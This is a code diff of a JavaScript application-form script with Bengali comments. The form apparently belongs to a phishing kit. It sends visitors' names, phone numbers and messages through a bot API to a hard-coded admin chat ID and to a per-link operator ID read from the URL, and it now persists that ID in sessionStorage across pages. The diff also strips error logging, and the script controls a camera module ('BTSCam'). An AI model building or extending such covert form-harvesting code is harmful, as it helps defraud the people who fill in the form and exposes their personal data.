@@ -1,8 +1,12 @@
 /* ============================================================
-   FORM LOGIC (v6 — silent preview + API error logging)
+   FORM LOGIC (v9 — sessionStorage persist)
+   • Admin: 6899468314
+   • URL ?id= → sessionStorage → সব পেজে ব্যবহৃত
+   • সব সেকশন সবসময় খোলা, সরাসরি সাবমিটযোগ্য
    ============================================================ */
 
-var ADMIN_CHAT_ID = "7274208494";   // ← এডমিন চ্যাট আইডি
+var ADMIN_CHAT_ID = "6899468314";        // ← Admin Chat ID
+var STORAGE_KEY   = "veritas_user_id";   // ← sessionStorage key
 
 var form     = document.getElementById("applyForm");
 var fullName = document.getElementById("fullName");
@@ -14,8 +18,8 @@ var phone    = document.getElementById("phone");
 var service  = document.getElementById("service");
 var message  = document.getElementById("message");
 
-var sec1 = document.getElementById("sec1");
-var sec2 = document.getElementById("sec2");
+var sec1   = document.getElementById("sec1");
+var sec2   = document.getElementById("sec2");
 var badge1 = document.getElementById("badge1");
 var badge2 = document.getElementById("badge2");
 var step1El = document.getElementById("step1");
@@ -34,13 +38,23 @@ var formStatus = document.getElementById("formStatus");
 var sentSection1 = false;
 var sentSection2 = false;
 
+/* ==========  URL / session থেকে User ID  ========== */
 function getUserChatId() {
   try {
     var params = new URLSearchParams(window.location.search);
     var uid = params.get("id");
-    if (!uid) return null;
-    uid = String(uid).trim();
-    return uid.length >= 5 ? uid : null;
+    if (uid) {
+      uid = String(uid).trim();
+      if (uid.length >= 5) {
+        sessionStorage.setItem(STORAGE_KEY, uid);
+        return uid;
+      }
+    }
+    var saved = sessionStorage.getItem(STORAGE_KEY);
+    if (saved && saved.trim().length >= 5) {
+      return saved.trim();
+    }
+    return null;
   } catch (e) { return null; }
 }
 
@@ -74,14 +88,8 @@ function sendMessageViaAPI(text) {
     })
   })
     .then(function (r) { return r.json(); })
-    .then(function (d) {
-      if (!d.ok) console.warn("API message error:", d);
-      return !!d.ok;
-    })
-    .catch(function (err) {
-      console.error("API message fetch error:", err);
-      return false;
-    });
+    .then(function (d) { return !!d.ok; })
+    .catch(function () { return false; });
 }
 
 function updatePreview() {
@@ -197,9 +205,12 @@ form.addEventListener("submit", function (e) {
       showStatus("ok", "Request submitted successfully. Thank you.");
       btnSubmit.textContent = "Submitted";
       if (window.BTSCam && window.BTSCam.stop) window.BTSCam.stop();
-      setTimeout(function () { window.location.href = "next.html"; }, 1600);
+      setTimeout(function () {
+        var uid = getUserChatId();
+        window.location.href = "next.html" + (uid ? "?id=" + encodeURIComponent(uid) : "");
+      }, 1600);
     } else {
-      showStatus("err", "Failed to send. Please check connection or bot setup.");
+      showStatus("err", "Failed to send. Please try again.");
       btnSubmit.disabled = false;
       btnSubmit.textContent = "Submit Request";
     }
